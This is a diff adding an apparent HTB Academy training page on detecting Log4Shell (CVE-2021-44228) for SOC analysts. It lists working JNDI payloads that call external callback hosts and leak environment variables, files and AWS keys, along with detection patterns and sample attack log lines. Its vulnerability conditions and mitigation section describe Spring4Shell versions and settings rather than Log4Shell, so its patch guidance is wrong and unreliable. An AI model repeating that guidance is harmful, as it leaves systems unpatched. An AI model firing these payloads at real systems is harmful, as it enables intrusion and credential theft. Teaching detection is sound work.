@@ -1,0 +1,270 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Detecting Log4Shell Attack · HTB Academy Library</title>
+<meta name="description" content="Log4Shell, also known as CVE 2021 44228, was a critical security vulnerability discovered in the Apache Log4j library in December 2021. It allowed attackers to execute arbitrary code remotely, potentially leading to a…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Detecting Log4Shell Attack</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=defensive">Defensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Detecting Log4Shell Attack</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-defensive" href="../../modules/?category=defensive">Defensive</a></div>
+    <h1>Detecting Log4Shell Attack</h1>
+    <p class="module-summary">Log4Shell, also known as CVE 2021 44228, was a critical security vulnerability discovered in the Apache Log4j library in December 2021. It allowed attackers to execute arbitrary code remotely, potentially leading to a…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>5 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±10 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>5 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>2.103 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="detecting-log4shell-attack" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/detecting-log4shell-attack.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Introduction to Log4Shell<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Log4Shell, also known as CVE-2021-44228, was a critical security vulnerability discovered in the Apache Log4j library in December 2021. It allowed attackers to execute arbitrary code remotely, potentially leading to a complete compromise of affected systems.</p>
+<p>Log management plays a crucial role in maintaining the security and operational integrity of modern software systems. It allows organizations to track and analyze various events and activities, providing valuable insights and enabling proactive responses to potential threats. Apache Log4j, a widely adopted logging framework, has been a staple in the software development community for many years.</p>
+<p>However, in December 2021, a critical security vulnerability known as Log4Shell, with the official designation CVE-2021-44228, sent shockwaves through the industry. Log4Shell exposed a significant flaw within the Apache Log4j library, potentially leading to remote code execution and the complete compromise of affected systems. This discovery set off a race against time for organizations worldwide to secure their systems and protect their data from malicious actors.</p>
+<p>In this post, we will delve into the details of the Log4Shell vulnerability, explaining its implications, potential consequences, and the necessary steps to mitigate the risk. By understanding the nature of this vulnerability and implementing appropriate measures, security operations center (SOC) teams can effectively safeguard their organizations against Log4Shell attacks.</p>
+<p>Let's explore Log4Shell and its impact, as well as the strategies for defending against this critical security threat.</p>
+<hr>
+<h2 id="section-1-h2-1" class="anchored">What is Log4Shell?</h2>
+<p>Log4Shell, also known as CVE-2021-44228, is a critical security vulnerability that was discovered in the widely used Apache Log4j library. Log4j is a Java-based logging utility that enables developers to generate log messages from their applications, making it easier to track and troubleshoot issues during software development and operation.</p>
+<p>The Log4Shell vulnerability allows attackers to exploit a flaw in the Log4j library, potentially leading to remote code execution on affected systems. By leveraging this vulnerability, an attacker can inject malicious code into log messages and achieve arbitrary command execution on the targeted system.</p>
+<p>What makes Log4Shell particularly dangerous is its widespread usage and the extensive ecosystem of applications and systems that rely on Log4j for logging purposes. This vulnerability affects Log4j versions 2.0 and above, with certain subversions being more susceptible than others.</p>
+<p>The severity of Log4Shell is underscored by its Common Vulnerability Scoring System (CVSS) score of 10.0, which is the highest possible severity rating. This means that Log4Shell has the potential to cause significant damage and poses a serious threat to the security of affected systems.</p>
+<p>It is important to note that Log4Shell is not a standalone application or tool that can be directly targeted. Instead, it is a vulnerability within the Log4j library that can be exploited by attackers who have identified and are actively targeting systems running vulnerable versions of Log4j.</p>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Technical Details<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>The Log4Shell vulnerability exploits a deserialization flaw in Apache Log4j, allowing attackers to execute arbitrary code remotely. Deserialization is the process of converting an object into a byte stream, which can be transmitted over a network or stored in a file. When the object is received or retrieved, it is deserialized to recreate the original object. In the case of Log4Shell, the deserialization process can be manipulated to execute malicious commands.</p>
+<p>The vulnerability arises from a feature in Log4j called the JNDI (Java Naming and Directory Interface) lookup, which allows applications to retrieve and use resources from a naming/directory service, such as LDAP (Lightweight Directory Access Protocol) or DNS (Domain Name System). By default, Log4j performs JNDI lookups on the content of log messages, enabling dynamic configuration based on contextual information provided in the logs.</p>
+<p>The Log4Shell vulnerability can be exploited by crafting a log message that triggers a malicious JNDI lookup. An attacker can embed specific Java Naming and Directory Interface Reference (JNDIRef) syntax in the log message, which Log4j blindly interprets and performs a lookup using the specified reference. This allows an attacker to control the location from which Log4j retrieves the referenced object.</p>
+<p>The crafted log message can include a remote URL pointing to a malicious server under the attacker's control. When Log4j attempts to resolve the JNDI reference, it connects to the specified URL and retrieves a malicious object. Once the malicious object is deserialized, the attacker's code is executed within the context of the vulnerable application, potentially leading to arbitrary command execution.</p>
+<p>The Log4Shell vulnerability affects Log4j versions 2.0 and above, with versions 2.0 to 2.14.1 being particularly vulnerable. However, it is crucial to note that Log4j versions prior to 2.0 do not contain this vulnerability.</p>
+<p>The impact of Log4Shell can be severe, as successful exploitation can result in remote code execution and compromise of the affected system. Attackers can gain unauthorized access, escalate privileges, exfiltrate sensitive data, or perform other malicious activities depending on the context and permissions of the vulnerable application.</p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Check If You’re Vulnerable<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Although the Log4Shell vulnerability has the potential to allow complete control of a server, it's important to note that specific conditions must be met for the attack to be successful. Not everyone is at risk, as the exploit requires the following requirements to be present on the target system:</p>
+<ol>
+<li>Java Development Kit version 9 or later</li>
+<li>Apache Tomcat used as the servlet container</li>
+<li>Usage of the WAR (Web Application Resource) file format instead of the default JAR</li>
+<li>Dependencies on spring-webmvc or spring-webflux</li>
+<li>Spring framework versions 5.3.0 to 5.3.17, 5.2.0 to 5.2.19, or older</li>
+</ol>
+<p>It's worth mentioning that there may be additional, yet unknown, methods of exploiting the vulnerability. Therefore, it's important to stay vigilant and consider that the Log4Shell vulnerability could potentially be exploited in other ways as well.</p>
+<hr>
+<h2 id="section-3-h2-1" class="anchored">Example Payloads</h2>
+<p>This vulnerability can be easily identified due to its characteristic behavior of generating DNS requests to the specified address in the payload. As a result, payloads such as the following can be used to detect and analyze the presence of the vulnerability:</p>
+<ol>
+<li><code>${jndi:ldap://x${hostName}.L4J.lt4aev8pktxcq2qlpdr5qu5ya.canarytokens.com/a}</code> (utilizing canarytokens.com)</li>
+<li><code>${jndi:ldap://c72gqsaum5n94mgp67m0c8no4hoyyyyyn.interact.sh}</code> (using interactsh)</li>
+<li><code>${jndi:ldap://abpb84w6lqp66p0ylo715m5osfy5mu.burpcollaborator.net}</code> (using Burp Suite)</li>
+<li><code>${jndi:ldap://2j4ayo.dnslog.cn}</code> (using dnslog)</li>
+<li><code>${jndi:ldap://log4shell.huntress.com:1389/hostname=${env:HOSTNAME}/fe47f5ee-efd7-42ee-9897-22d18976c520}</code> (using huntress)</li>
+</ol>
+<p>These payloads are designed to trigger DNS requests to the specified endpoints, allowing security teams to monitor and track potential Log4Shell activity. By analyzing the DNS requests and associated logs, it becomes possible to identify any attempts to exploit the vulnerability.</p>
+<p>Certain platforms mentioned earlier provide the capability to include variable data in the logged information upon request. This feature serves two purposes:</p>
+<ol>
+<li><code>Verifying the vulnerability</code></li>
+</ol>
+<p>By including specific variable data, such as environment variables, in the payload, you can determine if the application is vulnerable. For instance, using a payload like <code>${jndi:ldap://jv-${sys:java.version}-hn-${hostName}.ei4frk.dnslog.cn/a}</code> allows you to check if a DNS request is received with the corresponding values from the environment variables.</p>
+<ol start="2">
+<li><code>Exfiltrating information</code></li>
+</ol>
+<p>Exploiting the vulnerability, you can abuse the log functionality to exfiltrate specific information. By crafting payloads that include sensitive data, such as credentials or internal system details, you can retrieve this information through the logged requests.</p>
+<p>For example, you can attempt to leak the following types of information:</p>
+<ul>
+<li>
+<p>Environment variables: <code>${env:ENV_VARIABLE_NAME}</code></p>
+</li>
+<li>
+<p>System properties: <code>${sys:systemProperty}</code></p>
+</li>
+<li>
+<p>File contents: <code>${file:/path/to/file}</code></p>
+</li>
+<li>
+<p>Network information: <code>${java.net.InetAddress.getLocalHost().getHostAddress()}</code></p>
+</li>
+</ul>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>Mitigation for Log4Shell<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Patches addressing the Log4Shell vulnerability are now available for various software components. For the Spring framework, it is advised to upgrade to secure versions 5.3.18 or 5.2.20. These patched versions address the vulnerability and provide enhanced security. Similarly, the Apache Software Foundation has released fixed versions of Apache Tomcat, including 10.0.20, 9.0.62, and 8.5.78, which close the attack vector on the Tomcat side. To complement the framework, the Spring developers have released patched versions of the Spring Boot extensions, namely 2.5.12 and 2.6.6, which depend on the secure Spring Framework version 5.3.18. If, for any reason, updating the software is not feasible, the official Spring website provides <a href="https://spring.io/blog/2022/03/31/spring-framework-rce-early-announcement" target="_blank" rel="noopener noreferrer">workarounds</a> that can be implemented to mitigate the Log4Shell vulnerability. However, it is highly recommended to apply the available patches or upgrades to ensure comprehensive security measures are in place.</p>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>SOC Analyst Perspective<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>As a SOC analyst, understanding the Log4Shell vulnerability is crucial for effectively securing your organization's systems. Here are some key points to consider from the SOC analyst's perspective:</p>
+<p>Interestingly, Log4Shell uses the JNDI attack vector that was previously presented at BlackHat USA 2016. Exploitation of the vulnerability allows a remote attacker to execute code on the application if it logs the attacker-supplied string value with the attacker’s JNDI LDAP server lookup. To trigger the vulnerability, an attacker needs to include a particular string in their requests, such as in user agents, that the application that uses the vulnerable Log4j library will log. The server then sends a request to the attacker’s address via JNDI. The attacker’s server, such as LDAP, responds by sending a path to a remote Java class file which gets injected into the vulnerable server process and executes the payload code. Additionally, administrators should be aware that threat actors can and have dumped secret data from environment variables, like AWS secret keys, to compromise the cloud. Let's review the payloads again and examine them in more detail.</p>
+<p><img class="md-image" src="../../assets/media/2b/2b4f7f71dfd82f58.webp" alt="" width="964" height="786" loading="lazy" decoding="async" data-full="../../assets/media/2b/2b4f7f71dfd82f58.webp" data-caption=""></p>
+<p>In these payloads, the "DNSDomain" placeholder should be replaced with the actual domain you want to use for DNS queries. By including these payloads in log messages, you can monitor for potential enumeration attempts or data exfiltration related to the Java version, hostname, operating system, Docker container ID, web root directory, and database password configuration.</p>
+<p>Or for the cloud, attacker can use;</p>
+<p><img class="md-image" src="../../assets/media/4b/4bf4f09f085622ac.webp" alt="" width="792" height="596" loading="lazy" decoding="async" data-full="../../assets/media/4b/4bf4f09f085622ac.webp" data-caption=""></p>
+<p>Additionally, it's important to mention that Log4Shell attacks can also be conducted through headers such as User-Agent etc. Attackers can attempt to exploit the Log4Shell vulnerability by injecting malicious payloads into headers sent to the vulnerable application.</p>
+<p>To detect Log4Shell attacks targeting website, you can create a detection rule using the following expression:</p>
+<ul>
+<li>
+<p>'<code>${jndi:ldap:/</code>'</p>
+</li>
+<li>
+<p>'<code>${jndi:rmi:/</code>'</p>
+</li>
+<li>
+<p>'<code>${jndi:ldaps:/</code>'</p>
+</li>
+<li>
+<p>'<code>${jndi:dns:/</code>'</p>
+</li>
+<li>
+<p>'<code>/$%7bjndi:</code>'</p>
+</li>
+<li>
+<p>'<code>%24%7bjndi:</code>'</p>
+</li>
+<li>
+<p>'<code>$%7Bjndi:</code>'</p>
+</li>
+<li>
+<p>'<code>%2524%257Bjndi</code>'</p>
+</li>
+<li>
+<p>'<code>%2F%252524%25257Bjndi%3A</code>'</p>
+</li>
+<li>
+<p>'<code>${jndi:${lower:</code>'</p>
+</li>
+<li>
+<p>'<code>${::-j}${</code>'</p>
+</li>
+<li>
+<p>'<code>${jndi:iiop</code>'</p>
+</li>
+<li>
+<p>'<code>${::-l}${::-d}${::-a}${::-p}</code>'</p>
+</li>
+<li>
+<p>'<code>${base64:JHtqbmRp</code>']</p>
+</li>
+</ul>
+<p>This detection rule checks if the header, POST Data or URL fields contain specific values associated with Log4Shell attacks. It searches for patterns commonly used in Log4Shell payloads targeting headers. If any of these patterns are found in the specified fields, it indicates a potential Log4Shell attack through headers.</p>
+<p>By implementing this detection rule within your security monitoring system or SIEM, you can identify and respond to Log4Shell attacks targeting headers, enabling proactive incident response and mitigation measures.</p>
+<p>To search for Log4Shell-related patterns in Nginx logs, you can use regular expressions or specific keywords to filter the log entries. Here's a regular expression that combines all the Log4Shell-related patterns:</p>
+<p>/(${?jndi:ldap:/|${?jndi:rmi:/|${?jndi:ldaps:/|${?jndi:dns:/|/$%7bjndi:|`%24%7bjndi:|`$%7Bjndi:|`%2524%257Bjndi|`%2F%252524%25257Bjndi%3A|${?jndi:${lower:|${?:-j}${?|${?jndi:iiop|${?:-l}${?:-d}${?:-a}${?:-p}|${?base64:JHtqbmRp)/gm</p>
+<hr>
+<h2 id="section-5-h2-1" class="anchored">Example Nginx Log</h2>
+<p><img class="md-image" src="../../assets/media/39/39bf28ee3d6bd3ee.webp" alt="" width="1600" height="348" loading="lazy" decoding="async" data-full="../../assets/media/39/39bf28ee3d6bd3ee.webp" data-caption=""></p>
+<p>This log entry represents a GET request from IP address 192.168.1.100 to the /index.html page. The server responds with a 200 status code, indicating a successful request. The size of the response is 612 bytes. The User-Agent field is set to "<code>${jndi:ldap:/</code>}", which suggests a potential Log4Shell attack.</p>
+<p><img class="md-image" src="../../assets/media/1a/1a69c886697d4079.webp" alt="" width="1600" height="366" loading="lazy" decoding="async" data-full="../../assets/media/1a/1a69c886697d4079.webp" data-caption=""></p>
+<p>This log entry represents a GET request from IP address 10.0.2.50 to the /search.php page. The query string q=* is appended with an attacking parameter jndi=ldap%3A%2F%2F${java:version}.exampledomain.com%2Fa, indicating a potential Log4Shell attack. In this case, the attack attempts to use the java:version variable to perform a JNDI LDAP lookup. The server responds with a 200 status code, indicating a successful request.</p>
+<p><img class="md-image" src="../../assets/media/bd/bd16665387112dc5.webp" alt="" width="1600" height="366" loading="lazy" decoding="async" data-full="../../assets/media/bd/bd16665387112dc5.webp" data-caption=""></p>
+<p>This log entry represents a GET request from IP address 10.0.2.50 to the /search.php page. The query string q=* is appended with an attacking parameter jndi=ldap%3A%2F%2F${env:AWS_ACCESS_KEY_ID}.exampledomain.com%2Fa, indicating a potential Log4Shell attack. In this case, the attack attempts to use the AWS_ACCESS_KEY_ID environment variable to perform a JNDI LDAP lookup.</p>
+<p>In conclusion, Log4Shell poses a significant security risk due to its potential for remote code execution and data exfiltration. SOC teams and security professionals should be vigilant and pay close attention to specific keywords indicative of Log4Shell attacks. These keywords include "${jndi:ldap:/", "${jndi:rmi:/", "${jndi:ldaps:/", "${jndi:dns:/", "/$%7bjndi:", "%24%7bjndi:", "$%7Bjndi:", "%2524%257Bjndi", "%2F%252524%25257Bjndi%3A", and other variations.</p>
+<p>By actively monitoring logs, including web server logs such as Nginx, and using intrusion detection systems (IDS), security teams can detect and respond to potential Log4Shell attacks promptly. Additionally, implementing proper mitigation measures, such as applying patches and configuration changes, is essential to protect systems against this vulnerability.</p>
+<p>It is crucial to stay up to date with the latest security advisories and patches released by relevant software vendors and actively communicate with the development and operations teams to ensure a coordinated response. By staying vigilant and taking proactive measures, organizations can minimize the risk associated with Log4Shell and safeguard their infrastructure from potential exploitation.</p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">5 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Introduction to Log4Shell</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">What is Log4Shell?</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Technical Details</span></a></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Check If You’re Vulnerable</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">Example Payloads</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>Mitigation for Log4Shell</span></a></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>SOC Analyst Perspective</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Example Nginx Log</a></li></ol></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../detecting-insecure-deserialization-vulnerabilities/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>Detecting Insecure Deserialization Vulnerabilities</strong></a>
+  <a class="module-nav-link next" href="../detecting-web-attacks-2/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>Detecting Web Attacks - 2</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
+      <div class="search-hint"><span>Ketik minimal 2 karakter.</span><span><kbd>↑</kbd><kbd>↓</kbd> navigasi <kbd>Enter</kbd> buka</span></div>
+    </div>
+    <div class="search-foot">Pencarian mencakup seluruh modul dan judul bagian materi.</div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" hidden>
+  <div class="lightbox-backdrop" data-lightbox-close></div>
+  <figure class="lightbox-figure">
+    <button class="icon-btn lightbox-close" type="button" data-lightbox-close aria-label="Tutup gambar"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    <img id="lightbox-img" alt="">
+    <figcaption><span id="lightbox-caption"></span><a id="lightbox-download" href="#" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh gambar</a></figcaption>
+  </figure>
+</div>
+
+<script src="../../assets/js/catalog.js"></script>
+<script src="../../assets/js/app.js"></script>
+</body>
+</html>
